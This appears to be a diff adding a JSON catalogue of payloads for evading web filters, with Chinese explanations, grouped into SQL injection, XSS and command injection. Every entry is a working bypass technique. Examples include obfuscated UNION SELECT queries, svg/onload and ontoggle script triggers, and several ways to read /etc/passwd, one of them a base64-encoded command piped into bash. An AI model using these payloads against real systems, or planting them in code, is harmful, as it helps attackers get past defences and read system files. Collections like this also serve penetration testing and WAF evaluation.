@@ -1,0 +1,28 @@
+{
+  "sql_injection": [
+    {"name": "Inline Comment", "logic": "在关键字中间插入内联注释拆分字符序列", "example": "SEL/**/ECT * FR/**/OM users"},
+    {"name": "Case Variation", "logic": "利用数据库对大小写不敏感的特性避开严格字符串匹配", "example": "uNiOn sElEcT 1,2,3"},
+    {"name": "URL Double Encoding", "logic": "通过两次编码绕过只执行一次解码的防御中间件", "example": "SELECT%2520*%2520FROM"},
+    {"name": "Hex Encoding", "logic": "将敏感字符串（如表名）转为十六进制数值", "example": "SELECT * FROM 0x7573657273"},
+    {"name": "Whitespace Alternative", "logic": "使用换行符(%0A)、制表符(%09)或括号代替空格", "example": "SELECT(username)FROM(users)"},
+    {"name": "Logical Operator Replacement", "logic": "使用符号代替关键字逻辑算子", "example": "admin' || '1'='1' (代替 OR)"},
+    {"name": "Char Function", "logic": "利用 CHAR() 函数构造敏感字符串以避开引号过滤", "example": "SELECT CHAR(100,101,102)"},
+    {"name": "Scientific Notation", "logic": "利用科学计数法绕过对数字常量的检测", "example": "WHERE id=1e0+1"}
+  ],
+  "xss": [
+    {"name": "Event Handler", "logic": "利用非 script 标签的事件触发器避开关键字拦截", "example": "<svg/onload=alert(1)>"},
+    {"name": "Tag Variation", "logic": "利用 HTML5 新标签或不常用标签执行脚本", "example": "<details open ontoggle=alert(1)>"},
+    {"name": "Javascript Protocol", "logic": "在伪协议中使用 HTML 实体编码", "example": "<a href=\"javascript:&#97;lert(1)\">Click</a>"},
+    {"name": "Context Breaking", "logic": "利用闭合标签或引号打破原始 HTML 结构注入新属性", "example": "\"><script>alert(1)</script>"},
+    {"name": "String Concatenation", "logic": "在 JS 中动态拼接敏感字符串躲避正则匹配", "example": "eval('ale'+'rt(1)')"},
+    {"name": "Template Literals", "logic": "使用反引号代替圆括号触发函数", "example": "alert`1`"},
+    {"name": "Encoding Bypass", "logic": "使用 Unicode 或 Base64 编码包装 Payload", "example": "<img src=x onerror=\"\\u0061lert(1)\">"}
+  ],
+  "command_injection": [
+    {"name": "Command Concatenation", "logic": "使用分号、逻辑与、逻辑或连接新命令", "example": "ls; cat /etc/passwd"},
+    {"name": "Variable Substitution", "logic": "利用环境变量拼接命令绕过字符串审计", "example": "a=c; b=at; $a$b /etc/passwd"},
+    {"name": "Path Wildcards", "logic": "利用通配符避开完整二进制路径名检测", "example": "/b?n/c?t /etc/p?sswd"},
+    {"name": "Empty String Injection", "logic": "在命令中间插入空字符串绕过关键词正则", "example": "c''at /etc/p'a'sswd"},
+    {"name": "Base64 Execution", "logic": "将命令通过 Base64 编码后解码执行", "example": "echo Y2F0IC9ldGMvcGFzc3dk | base64 -d | bash"}
+  ]
+}
